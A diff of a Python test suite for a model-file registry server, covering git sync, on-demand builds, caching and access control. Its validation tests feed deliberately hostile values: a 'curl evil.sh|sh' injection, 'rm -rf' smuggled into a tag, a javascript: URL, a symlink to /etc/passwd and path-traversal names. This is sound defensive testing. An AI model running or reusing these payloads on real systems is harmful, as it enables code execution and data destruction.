@@ -1,281 +1,438 @@
-"""Registry server + publisher: upload, versioning, download, access control."""
+"""Registry server: sync from git, versions, on-demand builds, cache, access control."""
 from __future__ import annotations
 
 import io
 import json
-import tarfile
+import os
+import subprocess
+import threading
+import time
 import zipfile
+from pathlib import Path
 
 import pytest
 from fastapi.testclient import TestClient
 
+from registry_server import sources
 from registry_server.app import create_app
-from tools import publish
+from registry_server.sources import BuildError
+from tools import sync as sync_cli
 
 TOKEN = "s3cret"
 AUTH = {"Authorization": f"Bearer {TOKEN}"}
-SHA_A, SHA_B, SHA_C = "a" * 40, "b" * 40, "ab" + "c" * 38
 
 
-def archive(files: dict[str, bytes]) -> bytes:
-    buf = io.BytesIO()
-    with tarfile.open(fileobj=buf, mode="w:gz") as tar:
-        for name, data in files.items():
-            info = tarfile.TarInfo(name)
-            info.size = len(data)
-            tar.addfile(info, io.BytesIO(data))
-    return buf.getvalue()
+class Upstream:
+    """A git repository standing in for the one on GitHub."""
+
+    def __init__(self, path: Path):
+        self.path = path
+        path.mkdir()
+        self.git("init", "-q", "-b", "main")
+        self.write({"pyproject.toml": "[project]\n", "uv.lock": "", "tools/build.py": "",
+                    "models/demo/model.py": "demo v1", "models/other/model.py": "other v1",
+                    "models/notes/README.md": "not a model"})
+        self.first = self.commit("first")
+
+    def git(self, *args: str) -> str:
+        return subprocess.run(
+            ["git", "-c", "user.name=t", "-c", "user.email=t@example.com", *args],
+            cwd=self.path, check=True, capture_output=True, text=True).stdout.strip()
+
+    def write(self, files: dict[str, str]) -> None:
+        for rel, text in files.items():
+            (self.path / rel).parent.mkdir(parents=True, exist_ok=True)
+            (self.path / rel).write_text(text)
+
+    def commit(self, message: str, files: dict[str, str] | None = None, date: str = "") -> str:
+        self.write(files or {})
+        self.git("add", "-A")
+        date = date or "2026-01-01T10:00:00Z"
+        subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@example.com",
+                        "commit", "-q", "--allow-empty", "-m", message],
+                       cwd=self.path, check=True, capture_output=True,
+                       env={"GIT_COMMITTER_DATE": date, "GIT_AUTHOR_DATE": date,
+                            "PATH": os.environ["PATH"]})
+        return self.git("rev-parse", "HEAD")
 
 
-def model_files(stl: bytes = b"solid a") -> dict[str, bytes]:
-    manifest = {
-        "bracket": {"stl": "bracket.stl", "step": "bracket.step", "bbox_mm": [1, 2, 3],
-                    "volume_cm3": 1.0},
-        "sketch:drill": {"svg": "sketches/drill.svg", "dxf": "sketches/drill.dxf",
-                         "bbox_mm": [1, 2], "area_cm2": 0.02},
-    }
-    return {
-        "manifest.json": json.dumps(manifest).encode(),
-        "bracket.stl": stl, "bracket.step": b"ISO-10303-21;",
-        "sketches/drill.svg": b"<svg/>", "sketches/drill.dxf": b"0",
-        "viewer/bracket.json": b"{}", "viewer/assembly.json": b"{}",
-        "renders/demo_iso.png": b"\x89PNG", "renders/demo.png": b"\x89PNG",
-    }
+class FakeBuilder:
+    """Stands in for `uv sync` + `python -m tools.build`: exports the model's source."""
+
+    def __init__(self):
+        self.calls: list[str] = []
+        self.gate = threading.Event()
+        self.gate.set()
+
+    def __call__(self, src: Path, model: str, out: Path) -> str:
+        self.gate.wait(10)
+        text = (src / "models" / model / "model.py").read_text()
+        self.calls.append(f"{model}:{text}")
+        if "broken" in text:
+            raise BuildError("Traceback: boom")
+        d, r = out / "exports" / model, out / "renders" / model
+        for sub in (d / "sketches", d / "viewer", r):
+            sub.mkdir(parents=True)
+        part = "a b;c" if "badname" in text else "bracket"
+        manifest = {
+            part: {"stl": "bracket.stl", "step": "bracket.step", "bbox_mm": [1, 2, 3],
+                   "volume_cm3": 1.0},
+            "sketch:drill": {"svg": "sketches/drill.svg", "dxf": "sketches/drill.dxf",
+                             "bbox_mm": [1, 2], "area_cm2": 0.02},
+        }
+        (d / "manifest.json").write_text(json.dumps(manifest))
+        (d / "bracket.stl").write_text(text)
+        (d / "bracket.step").write_text("ISO-10303-21;")
+        (d / "sketches/drill.svg").write_text("<svg/>")
+        (d / "sketches/drill.dxf").write_text("0")
+        (d / "viewer/bracket.json").write_text("{}")
+        (d / "viewer/assembly.json").write_text("{}")
+        (r / f"{model}_iso.png").write_bytes(b"\x89PNG")
+        return "exported"
 
 
 @pytest.fixture
-def client(tmp_path):
-    return TestClient(create_app(tmp_path, token=TOKEN))
+def up(tmp_path):
+    return Upstream(tmp_path / "upstream")
 
 
-def put(client, model="demo", sha=SHA_A, files=None, headers=AUTH, **meta):
-    return client.put(f"/api/models/{model}/versions/{sha}", params=meta, headers=headers,
-                      content=archive(files or model_files()))
+@pytest.fixture
+def builder():
+    return FakeBuilder()
 
 
-def test_upload_requires_token(client):
-    assert put(client, headers={}).status_code == 401
-    assert put(client, headers={"Authorization": "Bearer nope"}).status_code == 401
-    assert client.delete(f"/api/models/demo/versions/{SHA_A}").status_code == 401
+@pytest.fixture
+def data(tmp_path):
+    return tmp_path / "data"
+
+
+@pytest.fixture
+def client(data, up, builder):
+    return TestClient(create_app(data, token=TOKEN, repo_url=str(up.path), builder=builder))
+
+
+def sync(client, up, commit=None, headers=AUTH, **body):
+    body = {"repo": str(up.path), "commit": commit or up.first, "branch": "main"} | body
+    return client.post("/api/sync", json=body, headers=headers)
+
+
+def stl(client, ver, model="demo"):
+    return client.get(f"/files/{model}/{ver}/bracket.stl")
+
+
+def test_sync_requires_token(client, up):
+    assert sync(client, up, headers={}).status_code == 401
+    assert sync(client, up, headers={"Authorization": "Bearer nope"}).status_code == 401
+    assert client.delete(f"/api/models/demo/versions/{up.first}").status_code == 401
     assert client.get("/api/models").json()["models"] == []
 
 
-def test_uploads_disabled_without_configured_token(tmp_path):
-    c = TestClient(create_app(tmp_path, token=""))
-    assert put(c, headers={"Authorization": "Bearer "}).status_code == 503
+def test_writes_disabled_without_configured_token(data, up, builder):
+    c = TestClient(create_app(data, token="", repo_url=str(up.path), builder=builder))
+    assert sync(c, up, headers={"Authorization": "Bearer "}).status_code == 503
 
 
-def test_version_is_tagged_by_full_commit(client):
-    assert put(client, sha="abc1234").status_code == 422
-    assert put(client, model="../etc").status_code in (404, 422)
-    assert put(client, model="Bad-Name").status_code == 422
-
-
-def test_upload_then_browse_and_download(client):
-    r = put(client, ref="main", message="demo: first", repo="me/repo")
+def test_sync_registers_models_without_building(client, up, builder):
+    r = sync(client, up, pr=None, run_url="https://github.com/me/repo/actions/runs/1")
     assert r.status_code == 200, r.text
-    assert r.json()["url"] == f"/m/demo/{SHA_A}"
+    # first sync of a branch: every model of the commit (a directory with model.py) is new
+    assert r.json() == {"commit": up.first, "models": ["demo", "other"], "unchanged": [],
+                        "url": f"/?commit={up.first}"}
+    assert builder.calls == []
 
-    (m,) = client.get("/api/models").json()["models"]
-    assert m["name"] == "demo" and m["versions"] == 1
-    assert m["latest"]["commit"] == SHA_A
-    assert m["latest"]["parts"] == ["bracket"] and m["latest"]["sketches"] == ["drill"]
-    assert m["latest"]["thumbnail"] == "renders/demo_iso.png"
+    models = client.get("/api/models").json()["models"]
+    assert [m["name"] for m in models] == ["demo", "other"]
+    v = models[0]["latest"]
+    assert v["commit"] == up.first and v["ref"] == "main" and v["message"] == "first"
+    assert v["status"] == "pending" and v["parts"] == [] and v["thumbnail"] is None
+    assert v["committed_at"].startswith("2026-01-01T10:00:00")
+    assert builder.calls == []      # listing never builds
 
-    v = client.get(f"/api/models/demo/versions/{SHA_A}").json()
-    assert v["ref"] == "main" and v["message"] == "demo: first" and v["repo"] == "me/repo"
+
+def test_viewing_a_version_builds_it_once(client, up, builder):
+    sync(client, up, models=["demo"])
+    builder.gate.clear()
+    v = client.get("/api/models/demo/versions/latest").json()
+    assert v["status"] == "building" and v["files"] == []
+    assert client.get("/api/models/demo").json()["versions"][0]["status"] == "building"
+    builder.gate.set()
+    for _ in range(100):
+        v = client.get(f"/api/models/demo/versions/{up.first}").json()
+        if v["status"] != "building":
+            break
+        time.sleep(0.05)
+    assert v["status"] == "ready" and v["log"] == "exported" and v["built_at"]
     assert v["scenes"] == ["assembly", "bracket"]  # assembly first
     assert {"path": "bracket.stl", "size": 7} in v["files"]
     assert v["parts"] == {"bracket": {"stl": "bracket.stl", "step": "bracket.step",
                                       "bbox_mm": [1.0, 2.0, 3.0], "volume_cm3": 1.0}}
     assert v["sketches"]["drill"]["dxf"] == "sketches/drill.dxf"
-    assert v["pr"] is None and v["uploaded_at"].endswith("Z")
+    assert v["thumbnail"] == "renders/demo_iso.png"
+    assert client.get("/api/models").json()["models"][0]["latest"]["parts"] == ["bracket"]
+    assert builder.calls == ["demo:demo v1"]
 
-    f = client.get(f"/files/demo/{SHA_A}/bracket.stl")
-    assert f.content == b"solid a" and f.headers["cache-control"] == "no-cache"
+
+def test_download_builds_and_serves_from_cache(client, up, builder, data):
+    sync(client, up, models=["demo"])
+    f = stl(client, up.first)       # no page view before: the download itself builds
+    assert f.status_code == 200 and f.content == b"demo v1"
+    assert f.headers["cache-control"] == "no-cache"
     assert f.headers["x-content-type-options"] == "nosniff"
     assert f.headers["content-security-policy"] == "sandbox"
-    assert f.headers["etag"]
-    assert client.head(f"/files/demo/{SHA_A}/bracket.stl").status_code == 200
-    assert f.headers["access-control-allow-origin"] == "*"
-    d = client.get(f"/files/demo/{SHA_A}/bracket.stl?download=1")
+    assert f.headers["etag"] and f.headers["access-control-allow-origin"] == "*"
+    assert client.head(f"/files/demo/{up.first}/bracket.stl").status_code == 200
+    d = client.get(f"/files/demo/{up.first}/bracket.stl?download=1")
     assert 'filename="demo-bracket.stl"' in d.headers["content-disposition"]
-    assert client.get(f"/files/demo/{SHA_A}/sketches/drill.dxf").status_code == 200
-    assert client.get(f"/files/demo/{SHA_A}/nope.stl").status_code == 404
+    assert client.get(f"/files/demo/{up.first}/sketches/drill.dxf").status_code == 200
+    assert client.get(f"/files/demo/{up.first}/renders/demo_iso.png").status_code == 200
+    assert client.get(f"/files/demo/{up.first}/nope.stl").status_code == 404
 
-    z = zipfile.ZipFile(io.BytesIO(client.get(f"/files/demo/{SHA_A}.zip").content))
+    z = zipfile.ZipFile(io.BytesIO(client.get(f"/files/demo/{up.first}.zip").content))
     names = set(z.namelist())
     assert {"demo/bracket.stl", "demo/bracket.step", "demo/sketches/drill.dxf"} <= names
     assert not any(n.startswith("demo/viewer/") for n in names)  # viewer data is not a deliverable
+    assert builder.calls == ["demo:demo v1"]        # one build served all of the above
+    assert not list((data / "cache" / "tmp").iterdir())
 
 
-def test_versions_latest_prefix_and_tag(client):
-    put(client, sha=SHA_A, ref="main", files=model_files(b"A"))
-    put(client, sha=SHA_B, ref="model/demo-change", pr="7", files=model_files(b"B"))
-    put(client, sha=SHA_C, ref="main", tag="v1.0.0", files=model_files(b"C"))
+def test_cache_survives_restart_and_can_be_dropped(client, up, builder, data):
+    import shutil
+
+    sync(client, up, models=["demo"])
+    assert stl(client, "latest").content == b"demo v1"
+    again = TestClient(create_app(data, token=TOKEN, repo_url=str(up.path), builder=builder))
+    assert stl(again, "latest").content == b"demo v1"
+    assert len(builder.calls) == 1
+    shutil.rmtree(data / "cache")   # the cache is disposable: rebuilt from the snapshot
+    third = TestClient(create_app(data, token=TOKEN, repo_url=str(up.path), builder=builder))
+    assert stl(third, "latest").content == b"demo v1"
+    assert len(builder.calls) == 2
+
+
+def test_only_affected_models_get_a_version(client, up, builder):
+    sync(client, up)
+    second = up.commit("demo: change", {"models/demo/model.py": "demo v2"},
+                       date="2026-02-01T10:00:00Z")
+    # CI names the affected models ...
+    r = sync(client, up, second, models=["demo"]).json()
+    assert r["models"] == ["demo"] and r["unchanged"] == ["other"]
+    assert r["url"] == f"/m/demo/{second}"
+    assert client.get("/api/models/demo").json()["latest"] == second
+    assert client.get("/api/models/other").json()["latest"] == up.first
+    assert len(client.get("/api/models/other").json()["versions"]) == 1
+    assert stl(client, "latest").content == b"demo v2"
+    assert stl(client, up.first).content == b"demo v1"     # the old snapshot still builds
+
+    # ... and when it does not, the registry finds them by comparing sources
+    third = up.commit("other: change", {"models/other/model.py": "other v2", "README.md": "x"},
+                      date="2026-03-01T10:00:00Z")
+    r = sync(client, up, third).json()
+    assert r["models"] == ["other"] and r["unchanged"] == ["demo"]
+    assert sync(client, up, third).json()["models"] == []  # nothing new: nothing changes
+    by_commit = client.get("/api/models", params={"commit": third}).json()["models"]
+    assert [m["name"] for m in by_commit] == ["other"]
+
+    assert sync(client, up, third, models=["gone"]).status_code == 422
+    assert sync(client, up, third, models=["notes"]).status_code == 422    # no model.py
+
+
+def test_commits_with_the_same_sources_share_a_build(client, up, builder):
+    sync(client, up, models=["demo"])
+    assert stl(client, up.first).content == b"demo v1"
+    docs = up.commit("docs", {"README.md": "hello"}, date="2026-02-01T10:00:00Z")
+    sync(client, up, docs, models=["demo"], branch=None, tag="v1.0.0")
+    assert stl(client, "v1.0.0").content == b"demo v1"
+    assert client.get(f"/api/models/demo/versions/{docs}").json()["status"] == "ready"
+    assert len(builder.calls) == 1
+
+
+def test_versions_latest_prefix_and_tag(client, up):
+    a = up.first
+    sync(client, up, a)
+    up.git("checkout", "-q", "-b", "model/demo-change")
+    b = up.commit("demo: B", {"models/demo/model.py": "B"}, date="2026-03-01T10:00:00Z")
+    sync(client, up, b, branch="model/demo-change", pr=7, models=["demo"])
+    up.git("checkout", "-q", "main")
+    c = up.commit("demo: C", {"models/demo/model.py": "C"}, date="2026-02-01T10:00:00Z")
+    sync(client, up, c, models=["demo"])
 
     lst = client.get("/api/models/demo").json()
-    assert {v["commit"] for v in lst["versions"]} == {SHA_A, SHA_B, SHA_C}
-    assert lst["latest"] in (SHA_A, SHA_C)
-
+    assert [v["commit"] for v in lst["versions"]] == [b, c, a]     # by commit date
     # a PR build never becomes "latest" while a default-branch build exists
-    put(client, sha=SHA_B, ref="model/demo-change", pr="7", files=model_files(b"B2"))
-    assert client.get("/files/demo/latest/bracket.stl").content in (b"A", b"C")
-    assert "no-cache" in client.get("/files/demo/latest/bracket.stl").headers["cache-control"]
-    # re-publishing a commit replaces it rather than adding a version
-    assert len(client.get("/api/models/demo").json()["versions"]) == 3
-    assert client.get(f"/files/demo/{SHA_B}/bracket.stl").content == b"B2"
+    assert lst["latest"] == c and stl(client, "latest").content == b"C"
+    assert client.get(f"/api/models/demo/versions/{b}").json()["pr"] == 7
 
-    assert client.get("/files/demo/bbbbbbb/bracket.stl").content == b"B2"   # sha prefix
-    assert client.get("/files/demo/v1.0.0/bracket.stl").content == b"C"     # tag alias
-    assert client.get("/files/demo/abcdef0/bracket.stl").status_code == 404
+    sync(client, up, b, branch="model/demo-change", pr=7, models=["demo"])
+    assert len(client.get("/api/models/demo").json()["versions"]) == 3     # re-sync: no new one
+    assert stl(client, b[:7]).content == b"B"                              # sha prefix
+    assert stl(client, "abcdef0").status_code == 404
     assert client.get("/api/models/demo/versions/zzz").status_code == 404
+    # CI re-run of the older commit: synced last, still not the latest
+    sync(client, up, a, models=["demo"])
+    assert client.get("/api/models/demo").json()["latest"] == c
 
-    by_commit = client.get("/api/models", params={"commit": SHA_B}).json()["models"]
-    assert [m["latest"]["commit"] for m in by_commit] == [SHA_B]
+
+def test_tag_survives_resync_and_can_move(client, up):
+    a = up.first
+    sync(client, up, a, branch=None, tag="v1.0.0", models=["demo"])
+    sync(client, up, a, models=["demo"])                           # branch build re-run
+    assert stl(client, "v1.0.0").content == b"demo v1"
+    b = up.commit("B", {"models/demo/model.py": "B"})
+    sync(client, up, b, branch=None, tag="v1.0.0", models=["demo"])    # tag re-pushed elsewhere
+    assert stl(client, "v1.0.0").content == b"B"
+    assert client.get(f"/api/models/demo/versions/{a}").json()["tag"] is None
+    assert client.get("/files/demo/v1.0.0.zip").status_code == 200
 
 
-def test_delete_version(client):
-    put(client)
-    assert client.delete(f"/api/models/demo/versions/{SHA_A}", headers=AUTH).status_code == 200
-    assert client.get("/api/models/demo").status_code == 404
+def test_failed_build_is_reported_cached_and_retried(client, up, builder, monkeypatch):
+    bad = up.commit("demo: broken", {"models/demo/model.py": "broken"})
+    sync(client, up, bad, models=["demo"])
+    r = stl(client, bad)
+    assert r.status_code == 500 and "build" in r.json()["detail"]
+    assert client.get(f"/files/demo/{bad}.zip").status_code == 500
+    v = client.get(f"/api/models/demo/versions/{bad}").json()
+    assert v["status"] == "failed" and "boom" in v["log"] and v["files"] == []
+    assert len(builder.calls) == 1          # the failure is cached, not retried per request
+    monkeypatch.setattr(sources, "RETRY_FAILED_AFTER", -1)      # ... but again after a while
+    stl(client, bad)
+    assert len(builder.calls) == 2
+    monkeypatch.setattr(sources, "RETRY_FAILED_AFTER", 600)
+    sync(client, up, bad, models=["demo"])  # CI re-run
+    stl(client, bad)
+    assert len(builder.calls) == 3
+
+
+def test_build_output_names_cannot_carry_shell(client, up):
+    bad = up.commit("demo: badname", {"models/demo/model.py": "badname"})
+    sync(client, up, bad, models=["demo"])
+    assert stl(client, bad).status_code == 500
+    assert "bad part / sketch name" in client.get(f"/api/models/demo/versions/{bad}").json()["log"]
+
+
+def test_tracks_one_repository(client, up, tmp_path, data, builder):
+    other = Upstream(tmp_path / "elsewhere")
+    assert sync(client, other).status_code == 409
+    # without REGISTRY_REPO the first synced repository is the one, and it must be https
+    free = TestClient(create_app(tmp_path / "d2", token=TOKEN, builder=builder))
+    r = sync(free, up)
+    assert r.status_code == 422 and "https" in r.json()["detail"]
+    assert not (tmp_path / "d2" / "repo.git").exists()
+    r = sync(client, up, commit="0" * 40)
+    assert r.status_code == 422 and "cannot get" in r.json()["detail"]
     assert client.get("/api/models").json()["models"] == []
 
 
-def test_rejects_hostile_archives(client, tmp_path):
-    assert put(client, files={"../../evil.txt": b"x"}).status_code == 422
-    buf = io.BytesIO()
-    with tarfile.open(fileobj=buf, mode="w:gz") as tar:
-        link = tarfile.TarInfo("link")
-        link.type, link.linkname = tarfile.SYMTYPE, "/etc/passwd"
-        tar.addfile(link)
-    r = client.put(f"/api/models/demo/versions/{SHA_A}", headers=AUTH, content=buf.getvalue())
-    assert r.status_code == 422
-    assert client.put(f"/api/models/demo/versions/{SHA_A}", headers=AUTH,
-                      content=b"not a tarball").status_code == 422
+def test_sync_request_is_validated(client, up):
+    assert sync(client, up, commit="abc1234").status_code == 422
+    assert sync(client, up, pr="not-a-number").status_code == 422
+    assert sync(client, up, bogus="x").status_code == 422
+    assert sync(client, up, run_url="javascript:alert(1)").status_code == 422
+    assert sync(client, up, run_url="http://insecure.example/run").status_code == 422
+    assert sync(client, up, tag="v1; rm -rf").status_code == 422
+    assert sync(client, up, models=["../etc"]).status_code == 422
+    assert sync(client, up, models=["Bad-Name"]).status_code == 422
     assert client.get("/api/models").json()["models"] == []
-    # absolute member names are made relative to the version directory, never honoured
-    assert put(client, files={"/abs.txt": b"x"}).status_code == 200
-    assert client.get(f"/files/demo/{SHA_A}/abs.txt").content == b"x"
-    assert not list(tmp_path.rglob("evil.txt")) and not list(tmp_path.rglob(".upload-*"))
-
-
-def test_file_path_cannot_escape_version(client, tmp_path):
-    put(client)
-    (tmp_path / "secret.txt").write_text("x")
-    assert client.get(f"/files/demo/{SHA_A}/%2e%2e/meta.json").status_code == 404
-    assert client.get(f"/files/demo/{SHA_A}/..%2f..%2f..%2f..%2fsecret.txt").status_code == 404
-
-
-def test_frontend_routes(client):
-    for path in ("/", "/m/demo", f"/m/demo/{SHA_A}"):
-        r = client.get(path)
-        assert r.status_code == 200 and "app.js" in r.text
-    assert client.get("/static/app.js").status_code == 200
-    assert client.get("/healthz").json() == {"ok": True}
-
-
-def test_publish_packs_exports_and_renders(tmp_path, client):
-    exports, renders = tmp_path / "exports", tmp_path / "renders"
-    for rel, data in model_files().items():
-        base = renders / "demo" if rel.startswith("renders/") else exports / "demo"
-        f = base / rel.removeprefix("renders/")
-        f.parent.mkdir(parents=True, exist_ok=True)
-        f.write_bytes(data)
-    payload = publish.pack("demo", exports, renders)
-    with tarfile.open(fileobj=io.BytesIO(payload)) as tar:
-        assert set(tar.getnames()) == set(model_files())
-    with pytest.raises(FileNotFoundError):
-        publish.pack("missing", exports, renders)
-
-    r = client.put(f"/api/models/demo/versions/{SHA_A}", headers=AUTH, content=payload)
-    assert r.status_code == 200
-    assert client.get(f"/files/demo/{SHA_A}/renders/demo_iso.png").status_code == 200
 
 
 def test_api_is_typed(client):
-    """Inputs are validated and every JSON endpoint declares its response model."""
-    assert put(client, pr="not-a-number").status_code == 422
-    assert put(client, bogus="x").status_code == 422           # unknown query parameter
-    bad = model_files() | {"manifest.json": b'{"bracket": {"stl": 1}}'}
-    assert put(client, files=bad).status_code == 422
-    assert client.get("/api/models").json()["models"] == []    # nothing half-stored
-    assert client.get("/api/models", params={"commit": "xyz"}).status_code == 422
-    assert put(client, pr="7").status_code == 200
-    assert client.get(f"/api/models/demo/versions/{SHA_A}").json()["pr"] == 7
-
+    """Every JSON endpoint declares its response model."""
     spec = client.get("/api/openapi.json").json()
     for path, ops in spec["paths"].items():
         for method, op in ops.items():
             if path.startswith("/api/") or path == "/healthz":
                 schema = op["responses"]["200"]["content"]["application/json"]["schema"]
                 assert "$ref" in schema, f"{method} {path} has no response model"
-    upload = spec["paths"]["/api/models/{model}/versions/{commit}"]["put"]
-    assert {p["name"] for p in upload["parameters"]} >= {"model", "commit", "ref", "pr", "tag"}
-    assert "application/gzip" in upload["requestBody"]["content"]
-    assert upload["security"]
+    post = spec["paths"]["/api/sync"]["post"]
+    assert post["security"]
+    body = spec["components"]["schemas"]["SyncRequest"]
+    assert set(body["required"]) == {"repo", "commit"}
+    assert set(body["properties"]) >= {"branch", "pr", "tag", "models", "run_url"}
 
 
-def test_latest_follows_commit_order_not_upload_order(client):
-    put(client, sha=SHA_A, ref="main", committed_at="2026-01-01T10:00:00Z", files=model_files(b"old"))
-    put(client, sha=SHA_B, ref="main", committed_at="2026-02-01T10:00:00Z", files=model_files(b"new"))
-    assert client.get("/files/demo/latest/bracket.stl").content == b"new"
-    # CI re-run of the older commit: uploaded last, still not the latest
-    put(client, sha=SHA_A, ref="main", committed_at="2026-01-01T10:00:00Z", files=model_files(b"old"))
-    assert client.get("/files/demo/latest/bracket.stl").content == b"new"
-    assert client.get("/api/models/demo").json()["latest"] == SHA_B
-    assert [v["commit"] for v in client.get("/api/models/demo").json()["versions"]] == [SHA_B, SHA_A]
-
-
-def test_tag_survives_rerun_and_can_move(client):
-    put(client, sha=SHA_A, tag="v1.0.0", files=model_files(b"A"))
-    put(client, sha=SHA_A, ref="main", files=model_files(b"A"))          # branch build re-run
-    assert client.get("/files/demo/v1.0.0/bracket.stl").content == b"A"
-    put(client, sha=SHA_B, tag="v1.0.0", files=model_files(b"B"))         # tag re-pushed elsewhere
-    assert client.get("/files/demo/v1.0.0/bracket.stl").content == b"B"
-    assert client.get(f"/api/models/demo/versions/{SHA_A}").json()["tag"] is None
-    assert client.get("/files/demo/v1.0.0.zip").status_code == 200
-
-
-def test_republished_commit_is_not_served_stale(client):
-    put(client, files=model_files(b"first"))
-    first = client.get(f"/files/demo/{SHA_A}/bracket.stl")
-    put(client, files=model_files(b"second build"))
-    second = client.get(f"/files/demo/{SHA_A}/bracket.stl")
-    assert second.content == b"second build"
-    assert "immutable" not in second.headers["cache-control"]
-    assert first.headers["etag"] != second.headers["etag"]
-
-
-def test_upload_metadata_cannot_carry_scripts_or_shell(client):
-    assert put(client, run_url="javascript:alert(1)").status_code == 422
-    assert put(client, run_url="http://insecure.example/run").status_code == 422
-    assert put(client, repo="not a repo").status_code == 422
-    assert put(client, tag="v1; rm -rf").status_code == 422
-    evil = "x; curl evil.sh|sh #"
-    manifest = {evil: {"stl": "a.stl", "step": "a.step", "bbox_mm": [1, 1, 1], "volume_cm3": 1}}
-    assert put(client, files={"manifest.json": json.dumps(manifest).encode(),
-                              "a.stl": b"x"}).status_code == 422
-    assert put(client, files={"a b;c.stl": b"x"}).status_code == 422
-    assert put(client, files={".hidden/x.stl": b"x"}).status_code == 422
+def test_delete_version(client, up):
+    sync(client, up, models=["demo"])
+    assert client.delete(f"/api/models/demo/versions/{up.first}", headers=AUTH).status_code == 200
+    assert client.get("/api/models/demo").status_code == 404
     assert client.get("/api/models").json()["models"] == []
-    assert put(client, run_url="https://github.com/me/repo/actions/runs/1").status_code == 200
 
 
-def test_bad_requests_and_corrupt_data_do_not_500(client, tmp_path):
-    put(client, sha=SHA_A)
-    put(client, sha=SHA_B)
-    assert client.get(f"/files/demo/{SHA_A}/%00").status_code == 404
-    assert client.get(f"/files/demo/{SHA_A}/" + "a" * 5000).status_code == 404
-    (tmp_path / "models" / "demo" / SHA_B / "meta.json").write_text("{ truncated")
+def test_file_path_cannot_escape_version(client, up, data):
+    sync(client, up, models=["demo"])
+    (data / "secret.txt").write_text("x")
+    assert client.get(f"/files/demo/{up.first}/%2e%2e/build.json").status_code == 404
+    assert client.get(f"/files/demo/{up.first}/..%2f..%2f..%2f..%2f..%2fsecret.txt").status_code == 404
+    assert client.get(f"/files/demo/{up.first}/%00").status_code == 404
+    assert client.get(f"/files/demo/{up.first}/" + "a" * 5000).status_code == 404
+
+
+def test_corrupt_data_does_not_500(client, up, data):
+    sync(client, up, models=["demo"])
+    b = up.commit("B", {"models/demo/model.py": "B"})
+    sync(client, up, b, models=["demo"])
+    (data / "models" / "demo" / b / "meta.json").write_text("{ truncated")
     listed = client.get("/api/models/demo")
     assert listed.status_code == 200
-    assert [v["commit"] for v in listed.json()["versions"]] == [SHA_A]
+    assert [v["commit"] for v in listed.json()["versions"]] == [up.first]
     assert client.get("/api/models").status_code == 200
 
 
-def test_interrupted_uploads_are_swept_at_startup(tmp_path):
-    leftover = tmp_path / "models" / "demo" / ".upload-abc"
-    leftover.mkdir(parents=True)
-    create_app(tmp_path, token=TOKEN)
-    assert not leftover.exists()
+def test_versions_uploaded_to_the_old_registry_are_built_from_source(data, up, builder):
+    """meta.json written by the upload-based registry: kept, its uploaded files dropped."""
+    v = data / "models" / "demo" / up.first
+    (v / "files").mkdir(parents=True)
+    (v / "files" / "bracket.stl").write_text("uploaded")
+    (v / "bundle.zip").write_text("zip")
+    (v / "meta.json").write_text(json.dumps({
+        "model": "demo", "commit": up.first, "ref": "main", "repo": "me/repo",
+        "uploaded_at": "2026-11-30T17:00:00Z", "parts": {}, "sketches": {}, "scenes": [],
+        "files": [{"path": "bracket.stl", "size": 8}]}))
+    client = TestClient(create_app(data, token=TOKEN, repo_url=str(up.path), builder=builder))
+    assert not (v / "files").exists() and not (v / "bundle.zip").exists()
+    rec = client.get("/api/models/demo/versions/latest").json()
+    assert rec["repo"] == "https://github.com/me/repo" and rec["synced_at"].startswith("2026-11-30")
+    assert stl(client, "latest").content == b"demo v1"     # fetched from the tracked repo
+
+
+def test_prebuild_builds_at_sync(data, up, builder):
+    c = TestClient(create_app(data, token=TOKEN, repo_url=str(up.path), builder=builder,
+                              prebuild=True))
+    sync(c, up, models=["demo"])
+    for _ in range(100):
+        if c.get("/api/models").json()["models"][0]["latest"]["status"] == "ready":
+            break
+        time.sleep(0.05)
+    assert builder.calls == ["demo:demo v1"]
+
+
+def test_frontend_routes(client, up):
+    for path in ("/", "/m/demo", f"/m/demo/{up.first}"):
+        r = client.get(path)
+        assert r.status_code == 200 and "app.js" in r.text
+    assert client.get("/static/app.js").status_code == 200
+    assert client.get("/healthz").json() == {"ok": True}
+
+
+def test_sync_cli_sends_the_deploy_event(client, up, tmp_path, monkeypatch):
+    """tools/sync.py (what CI runs) against the real endpoint."""
+    def fake_urlopen(req, timeout=None):
+        r = client.post(req.full_url.removeprefix("https://registry.example"),
+                        content=req.data, headers=dict(req.header_items()))
+        if r.status_code >= 400:
+            raise sync_cli.urllib.error.HTTPError(req.full_url, r.status_code, "", {},
+                                                  io.BytesIO(r.content))
+        return io.BytesIO(r.content)
+
+    monkeypatch.setattr(sync_cli.urllib.request, "urlopen", fake_urlopen)
+    monkeypatch.setenv("REGISTRY_TOKEN", TOKEN)
+    out, summary = tmp_path / "out", tmp_path / "summary"
+    args = ["--url", "https://registry.example/", "--repo", str(up.path), "--commit", up.first,
+            "--branch", "main", "--pr", "", "--tag", "", "--github-output", str(out),
+            "--summary", str(summary)]
+    sync_cli.main(["demo", "other", *args])
+    assert out.read_text() == f"url=https://registry.example/?commit={up.first}\n"
+    assert f"https://registry.example/m/demo/{up.first}" in summary.read_text()
+    assert len(client.get("/api/models").json()["models"]) == 2
+
+    monkeypatch.setenv("REGISTRY_TOKEN", "wrong")
+    with pytest.raises(SystemExit, match="HTTP 401"):
+        sync_cli.main(["demo", *args])
